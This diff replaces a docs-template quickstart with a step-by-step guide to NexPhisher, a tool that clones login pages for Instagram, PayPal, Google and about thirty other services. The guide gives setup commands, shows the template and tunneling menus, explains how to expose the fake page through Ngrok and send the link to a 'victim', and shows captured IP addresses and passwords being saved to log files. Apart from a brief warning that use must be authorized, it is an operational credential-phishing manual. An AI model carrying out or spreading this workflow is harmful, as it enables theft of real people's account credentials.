@@ -1,80 +1,198 @@
 ---
 title: "Quickstart"
-description: "Start building awesome documentation in minutes"
+description: "Run your first phishing simulation with NexPhisher from clone to captured credentials."
 ---
 
-## Get started in three steps
+<Warning>
+  NexPhisher is intended for authorized security testing and educational purposes only. Running phishing pages against real users without explicit permission is illegal. Only use this tool in environments you own or have written authorization to test.
+</Warning>
 
-Get your documentation site running locally and make your first customization.
+This guide walks through a complete end-to-end session: cloning the repo, launching NexPhisher, selecting a template, sharing the link, and viewing captured credentials.
 
-### Step 1: Set up your local environment
+## Full walkthrough
 
-<AccordionGroup>
-  <Accordion icon="copy" title="Clone your docs locally">
-    During the onboarding process, you created a GitHub repository with your docs content if you didn't already have one. You can find a link to this repository in your [dashboard](https://dashboard.mintlify.com).
-    
-    To clone the repository locally so that you can make and preview changes to your docs, follow the [Cloning a repository](https://docs.github.com/en/repositories/creating-and-managing-repositories/cloning-a-repository) guide in the GitHub docs.
-  </Accordion>
-  <Accordion icon="rectangle-terminal" title="Start the preview server">
-    1. Install the Mintlify CLI: `npm i -g mint`
-    2. Navigate to your docs directory and run: `mint dev`
-    3. Open `http://localhost:3000` to see your docs live!
-    
-    <Tip>Your preview updates automatically as you edit files.</Tip>
-  </Accordion>
-</AccordionGroup>
+<Steps>
+  <Step title="Clone and set up">
+    If you have not installed NexPhisher yet, clone the repository and run the setup script for your environment:
 
-### Step 2: Deploy your changes
+    ```bash
+    git clone git://github.com/htr-tech/nexphisher.git
+    cd nexphisher
+    bash setup
+    ```
 
-<AccordionGroup>
-  <Accordion icon="github" title="Install our GitHub app">
-    Install the Mintlify GitHub app from your [dashboard](https://dashboard.mintlify.com/settings/organization/github-app).
-    
-    Our GitHub app automatically deploys your changes to your docs site, so you don't need to manage deployments yourself.
-</Accordion>
-<Accordion icon="palette" title="Update your site name and colors">
-    For a first change, let's update the name and colors of your docs site.
+    For Termux on Android, use `bash tmux_setup` instead. See the [Installation](/installation) page for details on what each script installs.
+  </Step>
 
-    1. Open `docs.json` in your editor.
-    2. Change the `"name"` field to your project name.
-    3. Update the `"colors"` to match your brand.
-    4. Save and see your changes instantly at `http://localhost:3000`.
+  <Step title="Launch NexPhisher">
+    From inside the `nexphisher/` directory, start the tool:
 
-    <Tip>Try changing the primary color to see an immediate difference!</Tip>
-  </Accordion>
-</AccordionGroup>
+    ```bash
+    bash nexphisher
+    ```
 
-### Step 3: Go live
+    NexPhisher checks that `php`, `curl`, `ssh`, and `unzip` are available and that the `.htr/` and `.Modules/` directories exist. If any check fails, it will print an error and exit.
 
-<Accordion icon="rocket" title="Publish your docs">
-  1. Commit and push your changes.
-  2. Your docs will update and be live in moments!
-</Accordion>
+    Once all checks pass, the main menu is displayed:
+
+    ```
+          [::] Select Any Attack for Your Victim [::]
+
+     [01] Facebook    [11] Twitch      [21] DeviantArt    [99] About
+     [02] Instagram   [12] Pinterest   [22] Badoo         [00] Exit
+     [03] Google      [13] Snapchat    [23] Origin
+     [04] Microsoft   [14] Linkedin    [24] CryptoCoin
+     [05] Netflix     [15] Ebay        [25] Yahoo
+     [06] Paypal      [16] Dropbox     [26] Wordpress
+     [07] Steam       [17] Protonmail  [27] Yandex
+     [08] Twitter     [18] Spotify     [28] StackoverFlow
+     [09] Playstation [19] Reddit      [29] Vk
+     [10] Github      [20] Adobe       [30] XBOX
+    ```
+  </Step>
+
+  <Step title="Select a phishing template">
+    Type the number for the platform you want to simulate and press Enter. For this example, select **Instagram** by entering `02`:
+
+    ```
+    [~] Select an option: 02
+    ```
+
+    Some platforms (Facebook, Instagram, Google, VK) have multiple page variants. NexPhisher will show a sub-menu:
+
+    ```
+     [01] Traditional Login Page
+     [02] Auto Followers Login Page
+     [03] Blue Badge Verify Login Page
+    ```
+
+    Select the variant you want — for example, `01` for the traditional Instagram login page:
+
+    ```
+    [~] Select an option: 01
+    ```
+
+    NexPhisher copies the selected template files into `.htr/www/` and then shows the tunneling menu.
+  </Step>
+
+  <Step title="Select a tunneling option">
+    After selecting a template, the tunneling menu appears:
+
+    ```
+     [01] LocalHost
+     [02] Ngrok
+     [03] Serveo [Currently Down]
+     [04] LocalXpose
+     [05] LocalHostRun
+    ```
+
+    For internet-accessible links, choose **Ngrok** by entering `02`:
+
+    ```
+    [~] Select a Port Forwarding option: 02
+    ```
+
+    <Note>
+      The default tunneling option is Ngrok (option 02). Pressing Enter without typing a number selects Ngrok automatically.
+    </Note>
+
+    NexPhisher starts a local PHP server on `127.0.0.1:5555`, launches the Ngrok binary from `.htr/ngrok`, and queries the Ngrok API to retrieve the public URL. After a few seconds the URL is printed:
+
+    ```
+     [~] Send the link to victim: https://a1b2c3d4e5f6.ngrok.io
+    ```
+  </Step>
+
+  <Step title="Share the generated URL">
+    Send the URL printed in your terminal to the person you have authorization to test. When they open the link in a browser they will see a page that looks like the Instagram login page.
+
+    While waiting for a submission, the terminal displays:
+
+    ```
+     [~] Waiting for Login Info, Ctrl + C to exit.
+    ```
+
+    <Note>
+      NexPhisher polls for activity every 0.75 seconds. There is no additional configuration required — it captures data automatically as soon as the phishing page form is submitted.
+    </Note>
+  </Step>
+
+  <Step title="View captured credentials in real time">
+    When the target visits the phishing page, their IP address is captured first:
+
+    ```
+     [~] Victim IP Found !
+
+     [~] Victim IP: 203.0.113.42
+
+     [~] Saved: ip.txt
+    ```
+
+    When they submit the login form, the credentials appear immediately:
+
+    ```
+     [~] Login info Found !!
+
+     [~] Account: target_username
+
+     [~] Password:  s3cr3tpassword
+
+     [~] Saved: logs/instagram.log
+
+     [~] Waiting for Next Login Info, Ctrl + C to exit.
+    ```
+
+    NexPhisher continues waiting for additional submissions. Each new set of credentials is printed as it arrives.
+  </Step>
+
+  <Step title="Find saved credentials in the log file">
+    All captured credentials are appended to a log file named after the selected template, inside the `logs/` directory. For the Instagram template:
+
+    ```bash
+    cat logs/instagram.log
+    ```
+
+    The log file accumulates entries across multiple sessions. Each entry is written in the same format displayed in the terminal.
+
+    <Note>
+      The log file name always matches the internal website identifier used by NexPhisher. For example, the traditional Instagram template logs to `logs/instagram.log`, the auto-followers variant logs to `logs/ig_followers.log`, and the blue badge variant logs to `logs/ig_verify.log`.
+    </Note>
+  </Step>
+
+  <Step title="Exit the tool">
+    Press `Ctrl + C` at any time to stop NexPhisher. This kills the background PHP server, Ngrok process, and any active SSH tunnels, then exits cleanly.
+
+    ```
+     CTRL + C Pressed !!
+
+     Thanks for Using This Tool !!  Visit https://github.com/htr-tech for more
+    ```
+
+    You can also type `00` from the main menu to exit without starting a session.
+  </Step>
+</Steps>
+
+## Tunneling options at a glance
+
+| Option | Method | Public URL | Notes |
+|--------|--------|-----------|-------|
+| 01 | LocalHost | `http://127.0.0.1:5555` | Local network only |
+| 02 | Ngrok | `https://*.ngrok.io` | Binary included in `.htr/` |
+| 03 | Serveo | `https://*.serveo.net` | Currently down |
+| 04 | LocalXpose | `https://*.loclx.io` | Binary included in `.htr/`; supports custom subdomains |
+| 05 | LocalHostRun | `https://*.localhost.run` | Uses SSH to `ssh.localhost.run` |
+
+<Warning>
+  Serveo (option 03) is listed in the menu but is currently not operational. Selecting it will not produce a working public URL.
+</Warning>
 
 ## Next steps
 
-Now that you have your docs running, explore these key features:
-
 <CardGroup cols={2}>
-
-<Card title="Write Content" icon="pen-to-square" href="/essentials/markdown">
-  Learn MDX syntax and start writing your documentation.
-</Card>
-
-<Card title="Customize style" icon="palette" href="/essentials/settings">
-  Make your docs match your brand perfectly.
-</Card>
-
-<Card title="Add code examples" icon="square-code" href="/essentials/code">
-  Include syntax-highlighted code blocks.
-</Card>
-
-<Card title="API documentation" icon="code" href="/api-reference/introduction">
-  Auto-generate API docs from OpenAPI specs.
-</Card>
-
+  <Card title="Installation" icon="download" href="/installation">
+    Review what the setup scripts install and how runtime requirements are checked.
+  </Card>
+  <Card title="Phishing templates" icon="clone" href="/usage/phishing-templates">
+    Browse all 30+ available login page templates and their variants.
+  </Card>
 </CardGroup>
-
-<Note>
-  **Need help?** See our [full documentation](https://mintlify.com/docs) or join our [community](https://mintlify.com/community).
-</Note>
